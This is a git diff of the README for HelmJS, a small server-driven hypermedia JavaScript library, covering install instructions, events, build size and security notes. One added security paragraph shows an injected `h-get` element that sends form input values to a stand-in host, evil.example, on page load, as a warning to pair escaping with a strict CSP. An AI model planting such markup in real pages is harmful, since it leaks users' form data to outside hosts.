@@ -3,15 +3,17 @@
 **The smallest hypermedia library where the server, not the client, drives every
 state transition, and it all degrades to plain HTML.**
 
-~5.5KB gzipped · zero dependencies · TypeScript.
+6.5KB gzipped · zero dependencies · TypeScript.
 
 ```html
-<script src="https://unpkg.com/helmjs"></script>
+<script src="https://unpkg.com/@letdown2491/helmjs"></script>
 ```
 
 ```bash
-npm install helmjs
+npm install @letdown2491/helmjs
 ```
+
+The bundle is a self-contained IIFE: load it with a plain `<script>` (with or without `defer`), a `<script type="module">`, or `import '@letdown2491/helmjs'` from a bundler. It defines no globals. The package also ships TypeScript types for the event details (`HConfig`, `BeforeSwapDetail`, `HState`).
 
 ## Quick Start
 
@@ -21,7 +23,7 @@ npm install helmjs
 <div id="output"></div>
 
 <!-- Forms submit data -->
-<form action="/api/subscribe" h-post>
+<form action="/api/subscribe" method="post" h-post>
   <input name="email" type="email" required>
   <button>Subscribe</button>
 </form>
@@ -87,8 +89,7 @@ errors. With no `H-Retarget`, an error response is swapped into a conventional
 always requires a same-origin URL (a cross-origin value is ignored and emits
 `h:error`). `H-Redirect` is same-origin by default; cross-origin redirects are an
 open-redirect risk, so they require an explicit page-level opt-in:
-`<html h-allow-cross-origin>`. URLs are resolved against `location.href` before the
-origin check, so relative URLs always work.
+`<html h-allow-cross-origin>`. Even then, only `http:` and `https:` targets are followed, never a `javascript:` URL. URLs are resolved against `location.href` before the origin check, so relative URLs always work.
 
 **Security: HelmJS trusts your server's HTML, so never let untrusted HTML reach the
 DOM unescaped.** Swaps use `innerHTML`/`outerHTML`, so a response containing
@@ -104,6 +105,8 @@ wrap any region that renders raw user HTML in `[h-ignore]` so HelmJS skips it:
 <div h-ignore><!-- user-authored markdown/HTML: no h-* attribute here is activated --></div>
 ```
 
+**Security: cross-origin requests.** HelmJS sends its own request headers (`H-Request`, `H-Current-URL`, `H-Target`, `H-Selection-*`) only to same-origin URLs, so a request to another origin never learns the page's URL from HelmJS and stays a simple CORS request where possible. An `h-get` or `h-post` that names another origin is still honored, because the author wrote it, so injected markup outside `[h-ignore]` could send form values off-site (for example `<div h-get="https://evil.example" h-trigger="load" h-include="input">`). Besides escaping user content, a Content Security Policy with a strict `connect-src` stops that class of exfiltration.
+
 **H-Trigger timing.** `H-Trigger` fires *before* the swap (matching htmx's
 `HX-Trigger`), so its handlers observe the pre-swap DOM. Use
 `H-Trigger-After-Swap` when a handler needs to see the newly inserted content.
@@ -118,11 +121,7 @@ wrap any region that renders raw user HTML in `[h-ignore]` so HelmJS skips it:
 </body>
 ```
 
-Inside an `h-boost` container, plain `<a href>` and `<form action>` are upgraded to
-fetch + swap the `<body>` contents and push the URL. Links that should stay native
-(`target`, `download`, `#fragment`, cross-origin) are left alone, and any element can
-opt out with `h-boost="false"`. With JavaScript disabled, every one of these is just
-a normal link/form, and the browser does a full page load to the same destination.
+Inside an `h-boost` container, plain `<a href>` and `<form action>` are upgraded to fetch + swap the `<body>` contents and push the URL. Links and forms that should stay native (a `target` attribute, `download`, a `#fragment`, or another origin) are left alone, and any element can opt out with `h-boost="false"`. With JavaScript disabled, every one of these is just a normal link/form, and the browser does a full page load to the same destination.
 
 ### Graceful degradation contract
 
@@ -135,6 +134,7 @@ Every requesting element must resolve to a **working native control** when JS is
 - `h-post`/`put`/`patch`/`delete` on a bare element (e.g. `<button>`) take the URL
   from the `h-{method}` value and send no body, so they're JS-only enhancements
   (a form-less star toggle or Undo button) with no native no-JS equivalent.
+- GET and DELETE requests carry their fields in the query string, so a `<form h-delete>` still sends its hidden fields (such as a CSRF token).
 - HelmJS never strips `href`/`action`/`method`, and a control without a usable
   URL is never hijacked (it stays a plain element).
 
@@ -199,7 +199,7 @@ document.addEventListener('h:before-request', (e) => {
 })
 ```
 
-Events: `h:init`, `h:ready`, `h:before-request`, `h:before-swap`, `h:swapped`, `h:error`, `h:sse-message`
+Events: `h:init`, `h:ready`, `h:before-request`, `h:before-swap`, `h:swapped`, `h:error`, `h:busy`, `h:idle`, `h:sse-connect`, `h:sse-message`, `h:sse-error`. If the element that made a request has left the page by the time `h:swapped` or `h:error` fires, the event is also dispatched on `<html>`, so document-level listeners always see it.
 
 A `h:before-swap` listener can `preventDefault()`, do async work, then call
 `e.detail.swap(html, response?)` to re-enter the normal swap pipeline with
@@ -244,18 +244,11 @@ design choices:
 
 ## Size
 
-~5.5KB gzipped, zero runtime dependencies. The bulk buys the full server-driven
-control surface: the response headers above, which are what make the **server** the
-engine of state transitions rather than the client, plus `h-boost`, morph, prefetch,
-and the same-origin security hardening on response-driven navigation. The header
-surface is a compact dispatch (a handful of `res.headers.get` reads guarded by early
-returns; one shared `sameOrigin` helper and one swap-strategy regex), with no
-per-feature framework. Absent any `H-*` header, behavior is unchanged.
+6.5KB gzipped (16KB minified), zero runtime dependencies. The bulk buys the full server-driven control surface: the response headers above, which are what make the **server** the engine of state transitions rather than the client, plus `h-boost`, morph, prefetch, and the same-origin security hardening on response-driven navigation. Absent any `H-*` header, behavior is unchanged.
 
-The default swap is `inner` (predictable and small); `morph` is opt-in via
-`h-swap="morph"`. We ship a single batteries-included build: at ~5KB the savings
-from carving optional features out into a second build weren't worth the added
-complexity for users or maintainers.
+Every byte is squeezed at build time: esbuild bundles and minifies, terser runs a second compression pass, internal property names are mangled, and zopfli writes the gzip (smaller than `gzip -9`, and reproducible). Serve `dist/helm.js.gz` with `Content-Encoding: gzip` to ship exactly those bytes.
+
+The default swap is `inner` (predictable and small); `morph` is opt-in via `h-swap="morph"`. We ship a single batteries-included build: at this size the savings from carving optional features out into a second build weren't worth the added complexity for users or maintainers.
 
 ## Documentation
 
